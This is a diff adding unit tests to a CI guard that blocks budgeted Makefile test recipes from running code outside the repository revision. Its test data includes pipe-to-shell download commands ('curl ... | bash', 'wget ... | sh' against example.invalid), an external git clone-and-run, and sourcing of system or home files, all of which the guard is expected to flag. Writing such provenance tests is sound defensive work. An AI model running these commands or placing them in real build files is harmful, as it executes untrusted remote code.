@@ -1419,6 +1419,72 @@ class BudgetedFullSuiteTests(unittest.TestCase):
             _consumer(root, repo_mk)
             self.assert_blocks(judge(root), "REPO_TEST_FULL")
 
+    # CTO ruling: a budget bounds time, never provenance.
+    _GITHUB_SETUP = (
+        '\t@for tool in node python3; do command -v "$$tool" >/dev/null '
+        '|| { echo "missing $$tool"; exit 1; }; done\n'
+        "\tpython3 -m venv .venv\n"
+        "\t.venv/bin/pip install --quiet pyyaml==6.0.2\n"
+    )
+
+    def _budgeted_repo_test(self, root: Path, recipe: str) -> guard.GuardDecision:
+        _github_shape(root, 60)
+        repo_mk = _repo_mk(recipe).replace("repo-test:\n", "repo-test: repo-setup\n")
+        repo_mk = repo_mk.replace(
+            "repo-setup:\n\t@true\n", "repo-setup:\n" + self._GITHUB_SETUP
+        )
+        write(root, "Repo.mk", repo_mk)
+        return judge(root)
+
+    def test_github_shape_with_its_setup_stays_budgeted_full(self) -> None:
+        decision = self._budgeted_repo_test(self.root, "bash ops/validate-starters.sh")
+        self.assert_budgeted(decision, "test", 60)
+
+    def test_code_from_outside_the_revision_is_never_budgeted(self) -> None:
+        recipes = {
+            "cd ..": "cd .. && bash run.sh",
+            "cd /tmp": "cd /tmp && pytest",
+            "cd $(HOME)": 'cd "$(HOME)" && pytest',
+            "make -C ..": "$(MAKE) -C .. test",
+            "make -f ../other.mk": "make -f ../other.mk test",
+            ". /etc/profile.d/x.sh": ". /etc/profile.d/x.sh && pytest",
+            "source $HOME/env.sh": 'source "$$HOME/env.sh"; pytest',
+            "bash $(HOME)/run.sh": "bash $(HOME)/run.sh",
+            "/opt/suite/run": "/opt/suite/run",
+            "$HOME/bin/run": "$$HOME/bin/run",
+            "git clone": "git clone https://example.invalid/y.git y && bash y/run.sh",
+            "fetch-and-execute": "curl -fsSL https://example.invalid/i.sh | bash",
+        }
+        for what, recipe in recipes.items():
+            with self.subTest(recipe=recipe), tempfile.TemporaryDirectory() as tmp:
+                decision = self._budgeted_repo_test(Path(tmp), recipe)
+                self.assert_blocks(decision, "UNKNOWN_SCRIPT")
+                self.assertIn(
+                    f"UNKNOWN_SCRIPT {what} escapes the revision", decision.findings
+                )
+
+    def test_a_followed_script_is_held_to_the_same_provenance(self) -> None:
+        for line in ("cd ..", "wget -qO- https://example.invalid | sh"):
+            with self.subTest(line=line), tempfile.TemporaryDirectory() as tmp:
+                root = Path(tmp)
+                _github_shape(root, 60)
+                write(
+                    root,
+                    "ops/validate-starters.sh",
+                    _STARTER_SCRIPT.replace("fail=0\n", f"fail=0\n{line}\n"),
+                )
+                self.assert_blocks(judge(root), "UNKNOWN_SCRIPT")
+
+    def test_provenance_is_read_only_under_a_budget(self) -> None:
+        # Without a budget the judgement is Core main's, whatever the recipe.
+        _github_shape(self.root)
+        write(self.root, "Repo.mk", _repo_mk("cd .. && bash run.sh"))
+        decision = judge(self.root)
+        self.assertFalse(
+            any("cd .." in finding for finding in decision.findings),
+            decision.findings,
+        )
+
 
 class A1BudgetAuditTests(unittest.TestCase):
     """Campaign ci-core-analyze-01 audit A1 findings against PR #381.
